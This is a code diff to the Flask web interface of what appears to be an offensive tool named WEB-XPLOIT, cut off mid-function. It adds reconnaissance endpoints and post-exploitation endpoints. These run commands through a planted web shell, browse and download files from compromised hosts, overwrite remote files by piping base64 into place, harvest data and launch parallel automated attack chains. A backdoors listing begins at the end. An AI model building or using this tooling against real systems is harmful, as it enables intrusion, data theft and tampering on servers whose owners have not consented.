@@ -107,26 +107,37 @@ def create_app() -> Flask:
         try:
             from Design.header import BANNER
             from modules.jsonreader import read_app_data
+            from modules.attack_menu import AttackType
             data = read_app_data()
+            mod_count = len(AttackType)
         except Exception:
-            BANNER = "WEB-XPLOIT v2.0"
-            data = {"version": "2.0.0", "author": "Mikey", "last_updated_at": "2026-11-19"}
+            BANNER = "WEB-XPLOIT"
+            data = {"version": "2.3.0", "author": "Mikey", "last_updated_at": "2026-11-27"}
+            mod_count = 64
 
         return jsonify({
             "banner": BANNER.strip("\n"),
             "author": data.get("author", "Mikey"),
-            "version": data.get("version", "2.0.0"),
-            "last_updated": data.get("last_updated_at", "2026-11-19"),
-            "module_count": 63,
+            "version": data.get("version", "2.3.0"),
+            "last_updated": data.get("last_updated_at", "2026-11-27"),
+            "module_count": mod_count,
+            "loaded_modules": mod_count,
             "status": "ONLINE",
         })
 
     # ----------------------------------------------------------- scan API
+    _SCAN_PROFILES = {
+        "web": ["http", "https"],
+        "db": ["mysql", "postgres", "mssql", "mongodb", "redis", "elasticsearch", "memcached"],
+        "remote": ["ftp", "ssh", "smtp", "telnet", "vnc", "rdp", "ldap"],
+    }
+
     @app.route("/api/scan", methods=["POST"])
     def api_scan():
         data = request.get_json(silent=True) or {}
         host = (data.get("host") or "").strip()
-        services = data.get("services") or None
+        profile = (data.get("profile") or "all").strip().lower()
+        services = data.get("services") or _SCAN_PROFILES.get(profile) or None
         if not host:
             return jsonify({"error": "host required"}), 400
 
@@ -216,11 +227,13 @@ def create_app() -> Flask:
                         AttackType.WEB_WP_SCANNER, AttackType.WEB_API_SCAN, AttackType.WEB_SECRETS_SCAN,
                         AttackType.WEB_GRAPHQL, AttackType.HTTP_SCANNER, AttackType.DIR_MAP,
                         AttackType.EXPLOIT_UPLOAD, AttackType.SSL_SCAN,
+                        AttackType.SOURCE_FILE_INTEL,
                     ],
                 },
                 "auth": {
                     "title": "🔐 Authentication & Credentials",
                     "items": [
+                        AttackType.COOKIE_JWT,
                         AttackType.WEB_AUTH_BYPASS, AttackType.WEB_JWT_ATTACK,
                         AttackType.WEB_PHP_TYPE_JUGGLING, AttackType.WEB_NOSQL_INJECTION,
                         AttackType.BRUTEFORCE, AttackType.DICTIONARY, AttackType.WORDLIST,
@@ -247,7 +260,7 @@ def create_app() -> Flask:
                         AttackType.SMTP_SPOOF_CHAIN, AttackType.SMTP_HEADER_INJECTION,
                         AttackType.DOCKER_ESCAPE, AttackType.KUBE_SECRETS, AttackType.ELASTIC_DUMP,
                         AttackType.MEMCACHED_DUMP, AttackType.VNC_SCAN, AttackType.LDAP_ENUM,
-                        AttackType.TELNET_BRUTE,
+                        AttackType.TELNET_BRUTE, AttackType.SUBDOMAIN_ENUM,
                     ],
                 },
             }
@@ -467,6 +480,7 @@ def create_app() -> Flask:
 
         def _work() -> None:
             from modules.dir_bruteforce import directory_bruteforce
+            from modules.downloads import ensure_dir, host_dir
             wl_path = wordlist
 
             # Default to directories.txt (1,500 entries) when not specified or fallback needed
@@ -541,6 +555,8 @@ def create_app() -> Flask:
         port = int(data.get("port") or 0)
         attack_value = (data.get("attack") or "").strip()
         config_params = data.get("config") or {}
+        raw_slot = data.get("slot")
+        slot = int(raw_slot) if raw_slot in (0, 1, 2, "0", "1", "2") else None
 
         if not host or not attack_value:
             return jsonify({"error": "host and attack required"}), 400
@@ -548,7 +564,814 @@ def create_app() -> Flask:
         def _work() -> None:
             _dispatch(host, service, port, attack_value, config_params)
 
-        runner.run_in_thread(_work, kind="attack")
+        runner.run_in_thread(_work, kind="attack", slot=slot)
+        return jsonify({"status": "started", "slot": slot})
+
+    # ---- POST-ACCESS: list saved access points ----
+    @app.route("/api/access_points", methods=["GET"])
+    def api_access_points():
+        host = request.args.get("host", "").strip()
+        if not host:
+            return jsonify({"error": "host required"}), 400
+        try:
+            import sys
+            import os
+            sys.path.insert(0, os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
+            from modules.attacks.post_exploit import load_access_points
+            aps = load_access_points(host)
+            return jsonify({"host": host, "access_points": aps, "count": len(aps)})
+        except Exception as exc:
+            return jsonify({"error": str(exc), "access_points": [], "count": 0})
+
+    # ---- POST-ACCESS: web terminal command execution ----
+    @app.route("/api/web_terminal", methods=["POST"])
+    def api_web_terminal():
+        data = request.get_json(silent=True) or {}
+        host = (data.get("host") or "").strip()
+        port_num = int(data.get("port") or 80)
+        shell_path = (data.get("shell_path") or "/shell.php").strip()
+        cmd = (data.get("cmd") or "").strip()
+        token = (data.get("token") or "").strip()
+        tls = bool(data.get("tls", False))
+
+        if not host or not cmd:
+            return jsonify({"error": "host and cmd required"}), 400
+
+        try:
+            from modules.attacks.web_exploits import _req
+            headers = {"User-Agent": "Mozilla/5.0"}
+            if token:
+                headers["Authorization"] = f"Bearer {token}"
+                headers["Cookie"] = f"session={token}; auth={token}"
+            resp = _req(host, port_num, tls, shell_path, params={"cmd": cmd}, headers=headers)
+            if not resp:
+                return jsonify({"output": "(no response)", "status": 0})
+            output = (resp.get("body") or b"").decode("utf-8", "replace")
+            return jsonify({"output": output, "status": resp.get("status", 0)})
+        except Exception as exc:
+            return jsonify({"error": str(exc), "output": "", "status": 0})
+
+    # ---- POST-ACCESS: browse remote directory + permissions ----
+    @app.route("/api/browse_dir", methods=["POST"])
+    def api_browse_dir():
+        data = request.get_json(silent=True) or {}
+        host = (data.get("host") or "").strip()
+        port_num = int(data.get("port") or 80)
+        shell_path = (data.get("shell_path") or "/shell.php").strip()
+        dir_path = (data.get("path") or "/").strip()
+        token = (data.get("token") or "").strip()
+        tls = bool(data.get("tls", False))
+        if not host:
+            return jsonify({"error": "host required"}), 400
+        try:
+            from modules.attacks.web_exploits import _req
+            headers = {"User-Agent": "Mozilla/5.0"}
+            if token:
+                headers["Authorization"] = f"Bearer {token}"
+                headers["Cookie"] = f"session={token}; auth={token}"
+            cmd = (
+                f"ls -la {dir_path} 2>&1 && echo '--- PERMISSIONS ---' && "
+                f"stat -c '%A (%a) owner=%U:%G %n' {dir_path} 2>/dev/null; "
+                f"[ -r {dir_path} ] && echo 'READABLE: yes' || echo 'READABLE: no'; "
+                f"[ -w {dir_path} ] && echo 'WRITABLE: yes' || echo 'WRITABLE: no'"
+            )
+            resp = _req(host, port_num, tls, shell_path, params={"cmd": cmd}, headers=headers)
+            if not resp or resp.get("status", 0) == 404:
+                resp = _req(host, port_num, tls, dir_path, headers=headers, follow_redirects=True)
+            if not resp:
+                return jsonify({"output": "(no response)", "status": 0})
+            output = (resp.get("body") or b"").decode("utf-8", "replace")
+            return jsonify({"output": output, "status": resp.get("status", 0)})
+        except Exception as exc:
+            return jsonify({"error": str(exc), "output": "", "status": 0})
+
+    # ---- POST-ACCESS: download remote file by path ----
+    @app.route("/api/download_remote_file", methods=["POST"])
+    def api_download_remote_file():
+        import base64
+        data = request.get_json(silent=True) or {}
+        host = (data.get("host") or "").strip()
+        port_num = int(data.get("port") or 80)
+        shell_path = (data.get("shell_path") or "/shell.php").strip()
+        file_path = (data.get("path") or "").strip()
+        token = (data.get("token") or "").strip()
+        tls = bool(data.get("tls", False))
+        if not host or not file_path:
+            return jsonify({"error": "host and path required"}), 400
+        try:
+            from modules.attacks.web_exploits import _req
+            from modules.downloads import save_bytes
+            headers = {"User-Agent": "Mozilla/5.0"}
+            if token:
+                headers["Authorization"] = f"Bearer {token}"
+                headers["Cookie"] = f"session={token}; auth={token}"
+            body = b""
+            resp = _req(host, port_num, tls, file_path, headers=headers, follow_redirects=True)
+            if resp and resp.get("status") == 200:
+                body = resp.get("body") or b""
+            if not body and shell_path:
+                r2 = _req(host, port_num, tls, shell_path,
+                          params={"cmd": f"base64 {file_path} 2>/dev/null"}, headers=headers)
+                if r2:
+                    try:
+                        body = base64.b64decode((r2.get("body") or b"").strip())
+                    except Exception:
+                        pass
+            if not body:
+                return jsonify({"error": f"Could not retrieve {file_path}", "saved": ""}), 404
+            fname = os.path.basename(file_path) or "downloaded_file"
+            saved = save_bytes(body, fname, host=host, subdir="extracted")
+            return jsonify({"saved": saved, "bytes": len(body), "preview": body[:1000].decode("utf-8", "replace")})
+        except Exception as exc:
+            return jsonify({"error": str(exc)}), 500
+
+    # ---- POST-ACCESS: modify / write remote file ----
+    @app.route("/api/modify_file", methods=["POST"])
+    def api_modify_file():
+        import base64
+        data = request.get_json(silent=True) or {}
+        host = (data.get("host") or "").strip()
+        port_num = int(data.get("port") or 80)
+        shell_path = (data.get("shell_path") or "/shell.php").strip()
+        file_path = (data.get("path") or "").strip()
+        content = data.get("content") or ""
+        token = (data.get("token") or "").strip()
+        tls = bool(data.get("tls", False))
+        if not host or not file_path:
+            return jsonify({"error": "host and path required"}), 400
+        try:
+            from modules.attacks.web_exploits import _req
+            headers = {"User-Agent": "Mozilla/5.0"}
+            if token:
+                headers["Authorization"] = f"Bearer {token}"
+                headers["Cookie"] = f"session={token}; auth={token}"
+            b64 = base64.b64encode(content.encode("utf-8")).decode("ascii")
+            cmd = f"echo {b64} | base64 -d > {file_path} 2>&1 && ls -la {file_path}"
+            resp = _req(host, port_num, tls, shell_path, params={"cmd": cmd}, headers=headers)
+            if not resp:
+                return jsonify({"error": "No response from shell", "output": ""}), 502
+            output = (resp.get("body") or b"").decode("utf-8", "replace")
+            return jsonify({"output": output, "status": resp.get("status", 0)})
+        except Exception as exc:
+            return jsonify({"error": str(exc)}), 500
+
+    # ---- POST-ACCESS: trigger harvest ----
+    @app.route("/api/post_access", methods=["POST"])
+    def api_post_access():
+        data = request.get_json(silent=True) or {}
+        host = (data.get("host") or "").strip()
+        port_num = int(data.get("port") or 80)
+        service = (data.get("service") or "http").strip().lower()
+        access_method = data.get("access_method") or {}
+
+        if not host:
+            return jsonify({"error": "host required"}), 400
+
+        def _work() -> None:
+            try:
+                from modules.target import TargetInfo
+                from modules.attack_config import AttackConfig
+                from modules.attacks.post_exploit import harvest_all
+                target = TargetInfo(host=host, port=port_num, service=service, version="")
+                config = AttackConfig(attack_type=None, http_use_tls=(service == "https"))
+                summary = harvest_all(target, config, access_method)
+                runner.emit(
+                    f"[harvest] Complete — {summary.get('saved_files', 0)} files, "
+                    f"{summary.get('total_bytes', 0):,} bytes",
+                    "success",
+                )
+            except Exception as exc:
+                runner.emit(f"[harvest] Error: {exc}", "error")
+
+        runner.run_in_thread(_work, kind="harvest")
+        return jsonify({"status": "started"})
+
+    # -------------------------------------------------- domain info & CDN helper
+    def _collect_domain_info(domain: str) -> dict:
+        import ipaddress
+        import socket
+        import subprocess
+        import urllib.request
+
+        is_ip = False
+        try:
+            ipaddress.ip_address(domain)
+            is_ip = True
+        except ValueError:
+            pass
+
+        result = {
+            "domain": domain,
+            "is_ip": is_ip,
+            "ip": domain if is_ip else None,
+            "all_ips": [domain] if is_ip else [],
+            "is_cdn": False,
+            "proxied": False,
+            "cdn_name": None,
+            "cdn_evidence": [],
+            "whois": {"registrar": None, "creation_date": None, "expiry_date": None, "owner": None, "country": None, "name_servers": []},
+            "dns": {"mx": [], "ns": []},
+        }
+
+        if not is_ip:
+            try:
+                ips = sorted(set(info[4][0] for info in socket.getaddrinfo(domain, None)))
+                result["ip"] = ips[0] if ips else None
+                result["all_ips"] = ips
+            except Exception:
+                pass
+
+        # 1. CDN IP range check
+        try:
+            from modules.origin_ip import is_cdn_ip
+            for ip in result["all_ips"]:
+                if is_cdn_ip(ip):
+                    result["is_cdn"] = True
+                    result["proxied"] = True
+                    result["cdn_name"] = "Cloudflare / Fastly CDN Range"
+                    result["cdn_evidence"].append(f"IP {ip} matches known CDN CIDR")
+        except Exception:
+            pass
+
+        # 2. HTTP proxy / CDN header check (lightweight timeout)
+        for scheme in ("https", "http"):
+            try:
+                req = urllib.request.Request(
+                    f"{scheme}://{domain}/",
+                    method="HEAD",
+                    headers={"User-Agent": "Mozilla/5.0"},
+                )
+                with urllib.request.urlopen(req, timeout=2.0) as resp:
+                    hdrs = {k.lower(): v for k, v in resp.headers.items()}
+                    if "cf-ray" in hdrs or "cloudflare" in hdrs.get("server", "").lower():
+                        result["is_cdn"] = True
+                        result["proxied"] = True
+                        result["cdn_name"] = "Cloudflare"
+                        result["cdn_evidence"].append(f"HTTP header CF-Ray / Server: {hdrs.get('server', 'cloudflare')}")
+                    elif "x-amz-cf-id" in hdrs or "cloudfront" in hdrs.get("via", "").lower():
+                        result["is_cdn"] = True
+                        result["proxied"] = True
+                        result["cdn_name"] = "AWS CloudFront"
+                        result["cdn_evidence"].append("HTTP CloudFront header detected")
+                    elif "x-fastly-request-id" in hdrs or "fastly" in hdrs.get("via", "").lower():
+                        result["is_cdn"] = True
+                        result["proxied"] = True
+                        result["cdn_name"] = "Fastly"
+                        result["cdn_evidence"].append("HTTP Fastly header detected")
+                    elif "x-sucuri-id" in hdrs or "sucuri" in hdrs.get("server", "").lower():
+                        result["is_cdn"] = True
+                        result["proxied"] = True
+                        result["cdn_name"] = "Sucuri WAF"
+                        result["cdn_evidence"].append("HTTP Sucuri WAF header detected")
+                    elif "akamai" in hdrs.get("server", "").lower() or "x-akamai-transformed" in hdrs:
+                        result["is_cdn"] = True
+                        result["proxied"] = True
+                        result["cdn_name"] = "Akamai CDN"
+                        result["cdn_evidence"].append("HTTP Akamai header detected")
+                    break
+            except Exception:
+                continue
+
+        if is_ip:
+            return result
+
+        # 3. RDAP lookup (domain owner, registrar, dates, nameservers)
+        try:
+            from modules.subdomain_finder import _rdap_lookup
+            rdap = _rdap_lookup(domain, timeout=4)
+            if rdap.registrar:
+                result["whois"]["registrar"] = rdap.registrar
+            if rdap.creation_date:
+                result["whois"]["creation_date"] = rdap.creation_date
+            if rdap.expiration_date:
+                result["whois"]["expiry_date"] = rdap.expiration_date
+            if rdap.owner:
+                result["whois"]["owner"] = rdap.owner
+            if rdap.name_servers:
+                result["whois"]["name_servers"] = rdap.name_servers[:6]
+        except Exception:
+            pass
+
+        # 4. System whois fallback for missing fields
+        if not result["whois"]["registrar"] or not result["whois"]["owner"]:
+            try:
+                wh = subprocess.run(["whois", domain], capture_output=True, text=True, timeout=6)
+                if wh.returncode == 0 and wh.stdout:
+                    whois_text = wh.stdout
+                    def _whois_field(text, keys):
+                        for key in keys:
+                            for line in text.splitlines():
+                                if line.lower().startswith(key.lower() + ":"):
+                                    val = line.split(":", 1)[-1].strip()
+                                    if val:
+                                        return val
+                        return None
+                    result["whois"]["registrar"] = result["whois"]["registrar"] or _whois_field(whois_text, ["Registrar", "registrar"])
+                    result["whois"]["creation_date"] = result["whois"]["creation_date"] or _whois_field(whois_text, ["Creation Date", "created", "Domain Registration Date"])
+                    result["whois"]["expiry_date"] = result["whois"]["expiry_date"] or _whois_field(whois_text, ["Registry Expiry Date", "Expiry Date", "paid-till"])
+                    result["whois"]["owner"] = result["whois"]["owner"] or _whois_field(whois_text, ["Registrant Organization", "Registrant Name", "org", "owner"])
+                    result["whois"]["country"] = result["whois"]["country"] or _whois_field(whois_text, ["Registrant Country", "country"])
+            except Exception:
+                pass
+
+        # 5. DNS MX & NS via dig
+        try:
+            dig_mx = subprocess.run(["dig", "+short", "MX", domain], capture_output=True, text=True, timeout=3)
+            if dig_mx.returncode == 0:
+                result["dns"]["mx"] = [l.strip() for l in dig_mx.stdout.strip().splitlines() if l.strip()][:5]
+        except Exception:
+            pass
+        try:
+            dig_ns = subprocess.run(["dig", "+short", "NS", domain], capture_output=True, text=True, timeout=3)
+            if dig_ns.returncode == 0:
+                ns_list = [l.strip().rstrip(".") for l in dig_ns.stdout.strip().splitlines() if l.strip()][:6]
+                result["dns"]["ns"] = ns_list
+                if not result["whois"]["name_servers"]:
+                    result["whois"]["name_servers"] = ns_list
+        except Exception:
+            pass
+
+        return result
+
+    @app.route("/api/domain_info", methods=["POST"])
+    def api_domain_info():
+        data = request.get_json(silent=True) or {}
+        domain = (data.get("domain") or data.get("host") or "").strip()
+        domain = re.sub(r"^https?://", "", domain).split("/")[0].split(":")[0].strip()
+        if not domain:
+            return jsonify({"error": "domain required"}), 400
+        return jsonify(_collect_domain_info(domain))
+
+    # -------------------------------------------------- subdomains API
+    @app.route("/api/subdomains", methods=["POST"])
+    def api_subdomains():
+        data = request.get_json(silent=True) or {}
+        domain = (data.get("domain") or data.get("host") or "").strip()
+        domain = re.sub(r"^https?://", "", domain).split("/")[0].split(":")[0].strip()
+        max_brute = int(data.get("max_brute") or 120)
+        if not domain:
+            return jsonify({"error": "domain required"}), 400
+
+        def _work() -> None:
+            import ipaddress
+            try:
+                ipaddress.ip_address(domain)
+                runner.emit(f"[subdomains] {domain} is an IP address — skipping subdomain lookup.", "info")
+                runner.push_result("subdomains", {"domain": domain, "subdomains": [], "skipped": True})
+                return
+            except ValueError:
+                pass
+
+            from modules.subdomain_finder import find_subdomains, save_report
+            runner.emit(f"[subdomains] Enumerating subdomains (crt.sh + DNS brute-force) for {domain} ...", "info")
+            report = find_subdomains(
+                domain,
+                use_crtsh=True,
+                use_bruteforce=True,
+                max_brute=max_brute,
+                http_probe=True,
+                verbose=False,
+            )
+            alive = [s for s in report.subdomains if not s.is_wildcard]
+            try:
+                save_report(report)
+            except Exception:
+                pass
+
+            items = [
+                {
+                    "subdomain": s.subdomain,
+                    "ip": s.ip,
+                    "status": s.status,
+                    "http_status": s.http_status,
+                    "source": s.source,
+                }
+                for s in alive
+            ]
+            runner.push_result("subdomains", {
+                "domain": domain,
+                "subdomains": items,
+                "total": len(items),
+            })
+            runner.emit(f"[subdomains] Discovered {len(items)} active subdomain(s) for {domain}", "success")
+
+        runner.run_in_thread(_work, kind="subdomains", slot=1)
+        return jsonify({"status": "started", "domain": domain})
+
+    # -------------------------------------------------- auto recon API (parallel)
+    @app.route("/api/auto_recon", methods=["POST"])
+    def api_auto_recon():
+        data = request.get_json(silent=True) or {}
+        host = (data.get("host") or data.get("domain") or "").strip()
+        host = re.sub(r"^https?://", "", host).split("/")[0].split(":")[0].strip()
+        profile = (data.get("profile") or "all").strip().lower()
+        services = data.get("services") or _SCAN_PROFILES.get(profile) or None
+        if not host:
+            return jsonify({"error": "host required"}), 400
+
+        # Worker 0: Domain details, Owner, WHOIS, CDN/Proxy checker
+        def _recon_domain() -> None:
+            runner.emit(f"[recon:domain] Checking CDN/Proxy, DNS & WHOIS owner for {host} ...", "info")
+            info = _collect_domain_info(host)
+            runner.push_result("domain_info", info)
+            w = info.get("whois", {})
+            owner = w.get("owner") or "Redacted / Private"
+            reg = w.get("registrar") or "Unknown"
+            cdn_msg = f"PROXIED ({info.get('cdn_name')})" if info.get("proxied") else "DIRECT / UNPROXIED"
+            runner.emit(
+                f"[recon:domain] IP={info.get('ip') or '?'} | Status={cdn_msg} | Owner={owner} | Registrar={reg}",
+                "warning" if info.get("proxied") else "success",
+            )
+
+        # Worker 1: Subdomain enumeration
+        def _recon_subdomains() -> None:
+            import ipaddress
+            try:
+                ipaddress.ip_address(host)
+                runner.emit(f"[recon:subdomains] Target {host} is an IP — skipping subdomain enum.", "info")
+                runner.push_result("subdomains", {"domain": host, "subdomains": [], "skipped": True})
+                return
+            except ValueError:
+                pass
+            from modules.subdomain_finder import find_subdomains, save_report
+            runner.emit(f"[recon:subdomains] Scanning crt.sh + DNS for {host} ...", "info")
+            report = find_subdomains(host, use_crtsh=True, use_bruteforce=True, max_brute=100, http_probe=True, verbose=False)
+            alive = [s for s in report.subdomains if not s.is_wildcard]
+            try:
+                save_report(report)
+            except Exception:
+                pass
+            items = [
+                {
+                    "subdomain": s.subdomain,
+                    "ip": s.ip,
+                    "status": s.status,
+                    "http_status": s.http_status,
+                    "source": s.source,
+                }
+                for s in alive
+            ]
+            runner.push_result("subdomains", {"domain": host, "subdomains": items, "total": len(items)})
+            runner.emit(f"[recon:subdomains] Found {len(items)} subdomain(s)", "success")
+
+        # Worker 2: Open port & service detection
+        def _recon_ports() -> None:
+            from modules.port_scanner import scan_target, render_scan_summary
+            from modules.origin_ip import is_cdn_ip
+            import socket
+            runner.emit(f"[recon:ports] Scanning open ports on {host} (profile={profile}) ...", "info")
+            is_cdn = False
+            try:
+                resolved_ips = [info[4][0] for info in socket.getaddrinfo(host, None)]
+                is_cdn = any(is_cdn_ip(ip) for ip in resolved_ips)
+            except Exception:
+                pass
+            targets = scan_target(host, services)
+            try:
+                render_scan_summary(host, targets)
+            except Exception:
+                pass
+            runner.push_result("scan", {
+                "host": host,
+                "is_cdn": is_cdn,
+                "targets": [
+                    {"host": t.host, "port": t.port, "service": t.service, "version": t.version}
+                    for t in targets
+                ],
+            })
+            runner.emit(f"[recon:ports] Detected {len(targets)} open service(s)", "success")
+
+        runner.run_in_thread(_recon_domain, kind="recon-domain", slot=0)
+        runner.run_in_thread(_recon_subdomains, kind="recon-subdomains", slot=1)
+        runner.run_in_thread(_recon_ports, kind="recon-ports", slot=2)
+        return jsonify({"status": "started", "host": host, "workers": 3})
+
+    # -------------------------------------------------- parallel attack API
+    @app.route("/api/parallel_attack", methods=["POST"])
+    def api_parallel_attack():
+        data = request.get_json(silent=True) or {}
+        tasks = data.get("tasks")
+
+        # Mode A: Explicit list of up to 3 independent tasks for slots 0, 1, 2
+        if isinstance(tasks, list) and tasks:
+            launched = []
+            for idx, task in enumerate(tasks[:3]):
+                t_host = (task.get("host") or "").strip()
+                t_attack = (task.get("attack") or "").strip()
+                t_service = (task.get("service") or "").strip().lower()
+                t_port = int(task.get("port") or 0)
+                t_cfg = task.get("config") or {}
+                t_slot = int(task.get("slot") if task.get("slot") in (0, 1, 2) else idx)
+                if not t_host or not t_attack:
+                    continue
+
+                def _make_worker(h, s, p, a, c):
+                    return lambda: _dispatch(h, s, p, a, c)
+
+                runner.run_in_thread(
+                    _make_worker(t_host, t_service, t_port, t_attack, t_cfg),
+                    kind=f"parallel-{t_attack}",
+                    slot=t_slot,
+                )
+                launched.append({"slot": t_slot, "attack": t_attack, "host": t_host})
+            if not launched:
+                return jsonify({"error": "No valid tasks provided"}), 400
+            return jsonify({"status": "started", "launched": launched})
+
+        # Mode B: Automated Full-Auto Parallel across 2 or 3 workers
+        host = (data.get("host") or "").strip()
+        service = (data.get("service") or "http").strip().lower()
+        port = int(data.get("port") or (443 if service == "https" else 80))
+        workers = max(1, min(3, int(data.get("workers") or 3)))
+        config_params = data.get("config") or {}
+
+        if not host:
+            return jsonify({"error": "host or tasks required"}), 400
+
+        try:
+            from modules.attack_menu import AttackType
+            from modules.attack_registry import get_attacks, ATTACK_LABELS
+            from modules.attacks.full_auto import _SKIP, _SAFE_MODE_SKIP, _auto_config, _auto_log, is_in_scope
+            from modules.target import TargetInfo
+            from modules.attack_config import AttackConfig
+            from modules.downloads import ensure_dir, host_dir
+            from main import DISPATCH
+        except Exception as exc:
+            return jsonify({"error": str(exc)}), 500
+
+        target = TargetInfo(host=host, port=port, version="Unknown", service=service)
+        base_cfg = AttackConfig(attack_type=AttackType.FULL_AUTO, http_use_tls=(service == "https" or port in (443, 8443)))
+        if not is_in_scope(host, base_cfg):
+            return jsonify({"error": f"Target {host} is outside allowed scope"}), 400
+
+        ensure_dir_path = None
+        try:
+            ensure_dir_path = ensure_dir(host_dir(host))
+        except OSError:
+            pass
+        skip = set(_SKIP) | (_SAFE_MODE_SKIP if getattr(base_cfg, "safe_mode", True) else set())
+        ordered = [a for a in reversed(get_attacks(service)) if a not in skip and a in DISPATCH]
+        if not ordered:
+            return jsonify({"error": f"No parallelizable attacks for service {service}"}), 400
+
+        # Shard attacks round-robin across N worker slots (up to 3)
+        buckets = [[] for _ in range(workers)]
+        for i, atk in enumerate(ordered):
+            buckets[i % workers].append(atk)
+
+        try:
+            log_path = _auto_log(target) if ensure_dir_path else ""
+        except OSError:
+            log_path = ""
+
+        def _run_bucket(worker_idx: int, atks: list):
+            runner.emit(f"[Worker {worker_idx + 1}] Starting {len(atks)} automated modules on {host}:{port}", "system")
+            for idx_a, atk in enumerate(atks, 1):
+                label = ATTACK_LABELS.get(atk, atk.value)
+                runner.emit(f"\n[Worker {worker_idx + 1}] ({idx_a}/{len(atks)}) ▶ {label}", "info")
+                cfg = _auto_config(atk, target, base_cfg, [], log_path)
+                if config_params.get("http_path"):
+                    cfg.http_path = str(config_params["http_path"])
+                try:
+                    raw_res = DISPATCH[atk](target, cfg)
+                    if raw_res is not None:
+                        from modules.finding import FindingResult, VerificationStatus
+                        from modules.attacks.attack_chain import run_attack_chain
+                        findings = raw_res if isinstance(raw_res, list) else [raw_res]
+                        for f in findings:
+                            if isinstance(f, FindingResult) and f.verification_status in (
+                                VerificationStatus.VERIFIED, VerificationStatus.DETECTED
+                            ):
+                                run_attack_chain(target, cfg, f)
+                except Exception as exc:
+                    runner.emit(f"[Worker {worker_idx + 1}] Error in {atk.value}: {exc}", "error")
+            runner.emit(f"[Worker {worker_idx + 1}] Completed all assigned attacks.", "success")
+
+        launched = []
+        for idx in range(workers):
+            if buckets[idx]:
+                runner.run_in_thread(_run_bucket, idx, buckets[idx], kind=f"auto-worker-{idx}", slot=idx)
+                launched.append({"slot": idx, "count": len(buckets[idx]), "attacks": [a.value for a in buckets[idx]]})
+
+        return jsonify({"status": "started", "workers": len(launched), "launched": launched})
+
+    # -------------------------------------------------- CLI launcher API
+    @app.route("/api/launch_cli", methods=["POST"])
+    def api_launch_cli():
+        import shlex
+        import subprocess
+        data = request.get_json(silent=True) or {}
+        host = (data.get("host") or "").strip()
+        dry_run = bool(data.get("dry_run", True))
+        python_bin = sys.executable or "python3"
+        main_py = os.path.join(_REPO_ROOT, "main.py")
+        cli_cmd = f"cd {shlex.quote(_REPO_ROOT)} && {shlex.quote(python_bin)} {shlex.quote(main_py)}"
+        if host:
+            cli_cmd += f"  # Target: {host}"
+
+        launched = False
+        error = None
+        if not dry_run and sys.platform == "darwin":
+            try:
+                apple_script = (
+                    f'tell application "Terminal" to do script '
+                    f'"cd {shlex.quote(_REPO_ROOT)} && {shlex.quote(python_bin)} {shlex.quote(main_py)}"'
+                )
+                subprocess.Popen(["osascript", "-e", apple_script])
+                launched = True
+            except Exception as exc:
+                error = str(exc)
+
+        return jsonify({
+            "command": cli_cmd,
+            "launched": launched,
+            "platform": sys.platform,
+            "error": error,
+        })
+
+    # -------------------------------------------------- attack history API
+    def _read_host_access_points(hpath: str) -> list:
+        aps = []
+        json_path = os.path.join(hpath, "access_points.json")
+        jsonl_path = os.path.join(hpath, "access_points.jsonl")
+        if os.path.isfile(json_path):
+            try:
+                with open(json_path, encoding="utf-8") as fh:
+                    loaded = json.load(fh)
+                    if isinstance(loaded, list):
+                        aps.extend(loaded)
+            except Exception:
+                pass
+        if os.path.isfile(jsonl_path):
+            try:
+                with open(jsonl_path, encoding="utf-8") as fh:
+                    for line in fh:
+                        line = line.strip()
+                        if line:
+                            try:
+                                aps.append(json.loads(line))
+                            except Exception:
+                                pass
+            except Exception:
+                pass
+        return aps
+
+    @app.route("/api/attack_history", methods=["GET"])
+    def api_attack_history():
+        try:
+            from modules.downloads import DEFAULT_DOWNLOAD_DIR
+        except Exception:
+            DEFAULT_DOWNLOAD_DIR = os.path.join(_REPO_ROOT, "downloads")
+
+        history = []
+        if not os.path.isdir(DEFAULT_DOWNLOAD_DIR):
+            return jsonify({"history": [], "total_hosts": 0})
+
+        for host_dir_name in sorted(os.listdir(DEFAULT_DOWNLOAD_DIR)):
+            hpath = os.path.join(DEFAULT_DOWNLOAD_DIR, host_dir_name)
+            if not os.path.isdir(hpath) or host_dir_name.startswith("."):
+                continue
+
+            files = []
+            total_bytes = 0
+            oldest = None
+            newest = None
+            attack_types = set()
+
+            for root, _, fnames in os.walk(hpath):
+                for fname in fnames:
+                    if fname.startswith("."):
+                        continue
+                    fpath = os.path.join(root, fname)
+                    sz = os.path.getsize(fpath)
+                    mtime = os.path.getmtime(fpath)
+                    total_bytes += sz
+                    files.append(fname)
+                    if oldest is None or mtime < oldest:
+                        oldest = mtime
+                    if newest is None or mtime > newest:
+                        newest = mtime
+                    fname_lower = fname.lower()
+                    if "sqli" in fname_lower or "sql" in fname_lower:
+                        attack_types.add("sqli")
+                    elif "dir" in fname_lower or "spider" in fname_lower:
+                        attack_types.add("dirmap")
+                    elif "subdomain" in fname_lower:
+                        attack_types.add("subdomains")
+                    elif "access_points" in fname_lower:
+                        attack_types.add("shell_access")
+                    elif "config" in fname_lower or "wp-config" in fname_lower:
+                        attack_types.add("config_extract")
+                    elif "source" in fname_lower or "intel" in fname_lower:
+                        attack_types.add("file_intel")
+                    elif "scan" in fname_lower or "port" in fname_lower:
+                        attack_types.add("port_scan")
+                    elif "full_auto" in fname_lower:
+                        attack_types.add("full_auto")
+                    else:
+                        attack_types.add("exploit")
+
+            aps = _read_host_access_points(hpath)
+            if aps:
+                attack_types.add("shell_access")
+
+            history.append({
+                "host": host_dir_name,
+                "file_count": len(files),
+                "total_bytes": total_bytes,
+                "attack_types": sorted(attack_types),
+                "access_points": len(aps),
+                "latest_access": aps[-1] if aps else None,
+                "first_seen": time.strftime("%Y-%m-%d %H:%M", time.localtime(oldest)) if oldest else None,
+                "last_seen": time.strftime("%Y-%m-%d %H:%M", time.localtime(newest)) if newest else None,
+            })
+
+        history.sort(key=lambda x: x["last_seen"] or "", reverse=True)
+        return jsonify({"history": history, "total_hosts": len(history)})
+
+    # -------------------------------------------------- backdoors API (all hosts)
+    @app.route("/api/backdoors", methods=["GET"])
+    def api_backdoors():
+        try:
+            from modules.downloads import DEFAULT_DOWNLOAD_DIR
+        except Exception:
+            DEFAULT_DOWNLOAD_DIR = os.path.join(_REPO_ROOT, "downloads")
+
+        all_backdoors = []
+        if not os.path.isdir(DEFAULT_DOWNLOAD_DIR):
+            return jsonify({"backdoors": [], "total": 0})
+
+        for host_dir_name in sorted(os.listdir(DEFAULT_DOWNLOAD_DIR)):
